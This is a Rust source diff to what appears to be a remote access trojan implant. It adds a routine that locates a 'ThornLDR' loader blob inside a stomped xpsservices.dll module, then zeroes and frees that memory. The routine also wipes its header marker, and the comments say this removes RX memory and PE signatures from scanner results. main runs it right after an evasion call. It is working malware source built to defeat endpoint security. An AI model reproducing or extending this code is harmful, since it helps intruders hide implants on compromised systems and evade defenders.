@@ -21,8 +21,72 @@ fn build_rat_id(imp_id: &str) -> String {
     B64.encode(format!("{}:{}:{}:{}:{}", prefix, imp_id, username, hostname, domain))
 }
 
+/// Clean up the ThornLDR blob that injected us into this stomped module.
+/// The loader stashes blob info at the module base (wiped PE header area):
+///   [0..8]   "THORNBLB"
+///   [8..16]  blob_base  u64
+///   [16..24] blob_total u64
+///
+/// We VirtualProtect the blob to RW, zero it, then VirtualFree it.
+/// This removes RX private memory and PE signatures from scanner results.
+unsafe fn cleanup_loader_blob() {
+    use windows::core::s;
+    use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress};
+    use windows::Win32::Foundation::HMODULE;
+    use windows::core::PCSTR;
+
+    // Find our stomped module base
+    let h = match GetModuleHandleA(s!("xpsservices.dll")) {
+        Ok(h) => h.0 as *const u8,
+        Err(_) => return,
+    };
+
+    // Check for THORNBLB magic
+    if std::ptr::read_unaligned(h as *const [u8; 8]) != *b"THORNBLB" {
+        return;
+    }
+
+    let blob_base = std::ptr::read_unaligned(h.add(8) as *const u64) as *mut u8;
+    let blob_total = std::ptr::read_unaligned(h.add(16) as *const u64) as usize;
+
+    if blob_base.is_null() || blob_total == 0 {
+        return;
+    }
+
+    // Resolve VirtualProtect and VirtualFree from kernel32
+    let k32 = match GetModuleHandleA(s!("kernel32")) {
+        Ok(h) => h,
+        Err(_) => return,
+    };
+
+    type FnVirtualProtect = unsafe extern "system" fn(*mut u8, usize, u32, *mut u32) -> i32;
+    type FnVirtualFree    = unsafe extern "system" fn(*mut u8, usize, u32) -> i32;
+
+    let vp = match GetProcAddress(k32, PCSTR(b"VirtualProtect\0".as_ptr())) {
+        Some(f) => std::mem::transmute::<_, FnVirtualProtect>(f),
+        None => return,
+    };
+    let vf = match GetProcAddress(k32, PCSTR(b"VirtualFree\0".as_ptr())) {
+        Some(f) => std::mem::transmute::<_, FnVirtualFree>(f),
+        None => return,
+    };
+
+    // VirtualProtect blob to RW so we can zero it
+    let mut old_prot: u32 = 0;
+    if vp(blob_base, blob_total, 0x04 /* PAGE_READWRITE */, &mut old_prot) != 0 {
+        // Zero the entire blob
+        std::ptr::write_bytes(blob_base, 0, blob_total);
+        // Free the blob pages
+        vf(blob_base, 0, 0x8000 /* MEM_RELEASE */);
+    }
+
+    // Clear the info block from our header area so no trace remains
+    std::ptr::write_bytes(h as *mut u8, 0, 24);
+}
+
 fn main() {
     evasion::evade();
+    unsafe { cleanup_loader_blob() };
 
     let cfg     = unsafe { &*(&raw const config::IMPLANT_CONFIG) };
     let key     = cfg.key();
